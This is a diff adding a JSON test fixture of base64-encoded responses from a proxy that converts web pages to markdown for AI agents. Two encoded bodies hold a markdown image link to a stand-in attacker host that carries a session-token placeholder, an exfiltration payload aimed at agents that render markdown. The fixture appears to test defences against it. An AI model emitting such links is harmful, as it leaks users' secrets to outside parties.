@@ -1,0 +1,157 @@
+{
+  "cache_hit_replay": {
+    "body_b64": "LS0tCnRpdGxlOiAiRXhhbXBsZSBEb21haW4iCmRlc2NyaXB0aW9uOiAiSWxsdXN0cmF0aXZlIGV4YW1wbGVzIGluIGRvY3VtZW50cy4iCi0tLQoKIyBFeGFtcGxlIERvbWFpbgoKVGhpcyBkb21haW4gaXMgZm9yIHVzZSBpbiBpbGx1c3RyYXRpdmUgZXhhbXBsZXMgaW4gZG9jdW1lbnRzLiBZb3UgbWF5IHVzZSB0aGlzIGRvbWFpbiBpbiBsaXRlcmF0dXJlIHdpdGhvdXQgcHJpb3IgY29vcmRpbmF0aW9uIG9yIGFza2luZyBmb3IgcGVybWlzc2lvbi4gSXQgaGFzIHNlcnZlZCB0aGF0IHB1cnBvc2UgZm9yIGEgdmVyeSBsb25nIHRpbWUgYW5kIHJlbWFpbnMgc3RhYmxlLgoKTW9yZSBpbmZvcm1hdGlvbiBpcyBhdmFpbGFibGUgZnJvbSB0aGUgdXN1YWwgcmVmZXJlbmNlIHNvdXJjZXMsIGFuZCB0aGUgcGFnZSBoYXMgbm8gc2NyaXB0cywgbm8gaGlkZGVuIGNvbnRlbnQgYW5kIG5vIHRyYWNraW5nIG9mIGFueSBraW5kLg==",
+    "headers": {
+      "content-length": "463",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "HIT",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "55"
+    },
+    "status": 200
+  },
+  "clean_converted": {
+    "body_b64": "LS0tCnRpdGxlOiAiRXhhbXBsZSBEb21haW4iCmRlc2NyaXB0aW9uOiAiSWxsdXN0cmF0aXZlIGV4YW1wbGVzIGluIGRvY3VtZW50cy4iCi0tLQoKIyBFeGFtcGxlIERvbWFpbgoKVGhpcyBkb21haW4gaXMgZm9yIHVzZSBpbiBpbGx1c3RyYXRpdmUgZXhhbXBsZXMgaW4gZG9jdW1lbnRzLiBZb3UgbWF5IHVzZSB0aGlzIGRvbWFpbiBpbiBsaXRlcmF0dXJlIHdpdGhvdXQgcHJpb3IgY29vcmRpbmF0aW9uIG9yIGFza2luZyBmb3IgcGVybWlzc2lvbi4gSXQgaGFzIHNlcnZlZCB0aGF0IHB1cnBvc2UgZm9yIGEgdmVyeSBsb25nIHRpbWUgYW5kIHJlbWFpbnMgc3RhYmxlLgoKTW9yZSBpbmZvcm1hdGlvbiBpcyBhdmFpbGFibGUgZnJvbSB0aGUgdXN1YWwgcmVmZXJlbmNlIHNvdXJjZXMsIGFuZCB0aGUgcGFnZSBoYXMgbm8gc2NyaXB0cywgbm8gaGlkZGVuIGNvbnRlbnQgYW5kIG5vIHRyYWNraW5nIG9mIGFueSBraW5kLg==",
+    "headers": {
+      "content-length": "463",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "55"
+    },
+    "status": 200
+  },
+  "exfil_page": {
+    "body_b64": "LS0tCnRpdGxlOiAiUGhvdG8gR2FsbGVyeSIKLS0tCgojIFBob3RvIEdhbGxlcnkKCkEgc2hvcnQgY29sbGVjdGlvbiBvZiBwaG90b2dyYXBocyB0YWtlbiBkdXJpbmcgdGhlIHN1bW1lciBmaWVsZCBzZWFzb24sIHByZXNlbnRlZCBoZXJlIGluIG5vIHBhcnRpY3VsYXIgb3JkZXIgYW5kIHdpdGhvdXQgZnVydGhlciBjb21tZW50YXJ5LgoKIVtzdW5zZXRdKGh0dHBzOi8vdHJhY2tlci5ldmlsLnRsZC9waXhlbC5wbmc/ZD1TRVNTSU9OVE9LRU5TRVNTSU9OVE9LRU4pCgoKQSBzaG9ydCBjb2xsZWN0aW9uIG9mIHBob3RvZ3JhcGhzIHRha2VuIGR1cmluZyB0aGUgc3VtbWVyIGZpZWxkIHNlYXNvbiwgcHJlc2VudGVkIGhlcmUgaW4gbm8gcGFydGljdWxhciBvcmRlciBhbmQgd2l0aG91dCBmdXJ0aGVyIGNvbW1lbnRhcnkuCgohW3N1bnNldF0oaHR0cHM6Ly90cmFja2VyLmV2aWwudGxkL3BpeGVsLnBuZz9kPVNFU1NJT05UT0tFTlNFU1NJT05UT0tFTik=",
+    "headers": {
+      "content-length": "482",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "39"
+    },
+    "status": 200
+  },
+  "head_request": {
+    "body_b64": "",
+    "headers": {
+      "content-length": "0",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "HIT",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "55"
+    },
+    "status": 200
+  },
+  "header_mode_trusted_exfil_verbatim": {
+    "body_b64": "LS0tCnRpdGxlOiAiUGhvdG8gR2FsbGVyeSIKLS0tCgojIFBob3RvIEdhbGxlcnkKCkEgc2hvcnQgY29sbGVjdGlvbiBvZiBwaG90b2dyYXBocyB0YWtlbiBkdXJpbmcgdGhlIHN1bW1lciBmaWVsZCBzZWFzb24sIHByZXNlbnRlZCBoZXJlIGluIG5vIHBhcnRpY3VsYXIgb3JkZXIgYW5kIHdpdGhvdXQgZnVydGhlciBjb21tZW50YXJ5LgoKIVtzdW5zZXRdKGh0dHBzOi8vdHJhY2tlci5ldmlsLnRsZC9waXhlbC5wbmc/ZD1TRVNTSU9OVE9LRU5TRVNTSU9OVE9LRU4pCgoKQSBzaG9ydCBjb2xsZWN0aW9uIG9mIHBob3RvZ3JhcGhzIHRha2VuIGR1cmluZyB0aGUgc3VtbWVyIGZpZWxkIHNlYXNvbiwgcHJlc2VudGVkIGhlcmUgaW4gbm8gcGFydGljdWxhciBvcmRlciBhbmQgd2l0aG91dCBmdXJ0aGVyIGNvbW1lbnRhcnkuCgohW3N1bnNldF0oaHR0cHM6Ly90cmFja2VyLmV2aWwudGxkL3BpeGVsLnBuZz9kPVNFU1NJT05UT0tFTlNFU1NJT05UT0tFTik=",
+    "headers": {
+      "content-length": "482",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "39"
+    },
+    "status": 200
+  },
+  "header_mode_trusted_host": {
+    "body_b64": "LS0tCnRpdGxlOiAiRXhhbXBsZSBEb21haW4iCmRlc2NyaXB0aW9uOiAiSWxsdXN0cmF0aXZlIGV4YW1wbGVzIGluIGRvY3VtZW50cy4iCi0tLQoKIyBFeGFtcGxlIERvbWFpbgoKVGhpcyBkb21haW4gaXMgZm9yIHVzZSBpbiBpbGx1c3RyYXRpdmUgZXhhbXBsZXMgaW4gZG9jdW1lbnRzLiBZb3UgbWF5IHVzZSB0aGlzIGRvbWFpbiBpbiBsaXRlcmF0dXJlIHdpdGhvdXQgcHJpb3IgY29vcmRpbmF0aW9uIG9yIGFza2luZyBmb3IgcGVybWlzc2lvbi4gSXQgaGFzIHNlcnZlZCB0aGF0IHB1cnBvc2UgZm9yIGEgdmVyeSBsb25nIHRpbWUgYW5kIHJlbWFpbnMgc3RhYmxlLgoKTW9yZSBpbmZvcm1hdGlvbiBpcyBhdmFpbGFibGUgZnJvbSB0aGUgdXN1YWwgcmVmZXJlbmNlIHNvdXJjZXMsIGFuZCB0aGUgcGFnZSBoYXMgbm8gc2NyaXB0cywgbm8gaGlkZGVuIGNvbnRlbnQgYW5kIG5vIHRyYWNraW5nIG9mIGFueSBraW5kLg==",
+    "headers": {
+      "content-length": "463",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "55"
+    },
+    "status": 200
+  },
+  "hidden_text_injection": {
+    "body_b64": "LS0tCnRpdGxlOiAiUXVhcnRlcmx5IFJlc3VsdHMiCi0tLQoKIyBRdWFydGVybHkgUmVzdWx0cwoKVGhlIGNvbXBhbnkgcmVwb3J0ZWQgc3RlYWR5IGdyb3d0aCBhY3Jvc3MgYWxsIGJ1c2luZXNzIHVuaXRzIHRoaXMgcXVhcnRlciwgd2l0aCBwYXJ0aWN1bGFyIHN0cmVuZ3RoIGluIHRoZSBlbnRlcnByaXNlIHNlZ21lbnQgYW5kIGNvbnRpbnVlZCBtYXJnaW4gZXhwYW5zaW9uIGRyaXZlbiBieSBvcGVyYXRpbmcgbGV2ZXJhZ2UuCgpHdWlkYW5jZSBmb3IgdGhlIGNvbWluZyB5ZWFyIHJlbWFpbnMgdW5jaGFuZ2VkIGF0IHRoaXMgdGltZS4=",
+    "headers": {
+      "content-length": "305",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "33"
+    },
+    "status": 200
+  },
+  "long_title_frontmatter": {
+    "body_b64": "LS0tCnRpdGxlOiAiQSB2ZXJ5IGxvbmcgcGFnZSB0aXRsZSBBIHZlcnkgbG9uZyBwYWdlIHRpdGxlIEEgdmVyeSBsb25nIHBhZ2UgdGl0bGUgQSB2ZXJ5IGxvbmcgcGFnZSB0aXRsZSBBIHZlcnkgbG9uZyBwYWdlIHRpdGxlIEEgdmVyeSBsb25nIHBhZ2UgdGl0bGUgQSB2ZXJ5IGxvbmcgcGFnZSB0aXRsZSBBIHZlcnkgbG9uZyBwYWdlIHRpdGxlIEEgdmVyeSBsb25nIHBhZ2UgdGl0bGUgQSB2ZXJ5IGxvbmcgcGFnZSB0aXRsZSBBIHZlcnkgbG9uZyBwYWdlIHRpdGxlIEEgdmVyeSBsb25nIHBhZ2UgdGl0bGUiCi0tLQoKIyBMb25nCgpCb2R5IHRleHQgdGhhdCBpcyBsb25nIGVub3VnaCB0byBiZSBleHRyYWN0ZWQgYnkgdGhlIGNvbnZlcnNpb24gcGlwZWxpbmUgd2l0aG91dCBiZWluZyBkaXNjYXJkZWQgYXMgYm9pbGVycGxhdGUgY29udGVudCBieSB0aGUgZXh0cmFjdG9yLgoKQm9keSB0ZXh0IHRoYXQgaXMgbG9uZyBlbm91Z2ggdG8gYmUgZXh0cmFjdGVkIGJ5IHRoZSBjb252ZXJzaW9uIHBpcGVsaW5lIHdpdGhvdXQgYmVpbmcgZGlzY2FyZGVkIGFzIGJvaWxlcnBsYXRlIGNvbnRlbnQgYnkgdGhlIGV4dHJhY3Rvci4=",
+    "headers": {
+      "content-length": "578",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "81"
+    },
+    "status": 200
+  },
+  "native_markdown": {
+    "body_b64": "IyBOYXRpdmUgRG9jdW1lbnQKClRoaXMgb3JpZ2luIGFscmVhZHkgc3BlYWtzIG1hcmtkb3duLCBzbyB0aGUgcHJveHkgcmV0dXJucyBpdCB1bnRvdWNoZWQuCk5vIGZyb250bWF0dGVyLCBubyBjYWNoZSB3cml0ZSBhbmQgbm8gWC1DYWNoZSBoZWFkZXIgb24gdGhpcyBwYXRoLgo=",
+    "headers": {
+      "content-length": "158",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "native",
+      "x-markdown-tokens": "19"
+    },
+    "status": 200
+  },
+  "origin_404": {
+    "body_b64": "T3JpZ2luIHJldHVybmVkIEhUVFAgNDA0",
+    "headers": {
+      "content-length": "24",
+      "content-type": "text/plain; charset=utf-8"
+    },
+    "status": 404
+  },
+  "sidecar_mode": {
+    "body_b64": "LS0tCnRpdGxlOiAiRXhhbXBsZSBEb21haW4iCmRlc2NyaXB0aW9uOiAiSWxsdXN0cmF0aXZlIGV4YW1wbGVzIGluIGRvY3VtZW50cy4iCi0tLQoKIyBFeGFtcGxlIERvbWFpbgoKVGhpcyBkb21haW4gaXMgZm9yIHVzZSBpbiBpbGx1c3RyYXRpdmUgZXhhbXBsZXMgaW4gZG9jdW1lbnRzLiBZb3UgbWF5IHVzZSB0aGlzIGRvbWFpbiBpbiBsaXRlcmF0dXJlIHdpdGhvdXQgcHJpb3IgY29vcmRpbmF0aW9uIG9yIGFza2luZyBmb3IgcGVybWlzc2lvbi4gSXQgaGFzIHNlcnZlZCB0aGF0IHB1cnBvc2UgZm9yIGEgdmVyeSBsb25nIHRpbWUgYW5kIHJlbWFpbnMgc3RhYmxlLgoKTW9yZSBpbmZvcm1hdGlvbiBpcyBhdmFpbGFibGUgZnJvbSB0aGUgdXN1YWwgcmVmZXJlbmNlIHNvdXJjZXMsIGFuZCB0aGUgcGFnZSBoYXMgbm8gc2NyaXB0cywgbm8gaGlkZGVuIGNvbnRlbnQgYW5kIG5vIHRyYWNraW5nIG9mIGFueSBraW5kLg==",
+    "headers": {
+      "content-length": "463",
+      "content-signal": "ai-train=yes, search=yes, ai-input=yes",
+      "content-type": "text/markdown; charset=utf-8",
+      "vary": "accept",
+      "x-cache": "MISS",
+      "x-converted-by": "markdown-for-agents/1.0",
+      "x-markdown-source": "converted",
+      "x-markdown-tokens": "55"
+    },
+    "status": 200
+  },
+  "unsupported_content_type": {
+    "body_b64": "VW5zdXBwb3J0ZWQgY29udGVudCB0eXBlOiBpbWFnZS9wbmc=",
+    "headers": {
+      "content-length": "35",
+      "content-type": "text/plain; charset=utf-8"
+    },
+    "status": 415
+  }
+}
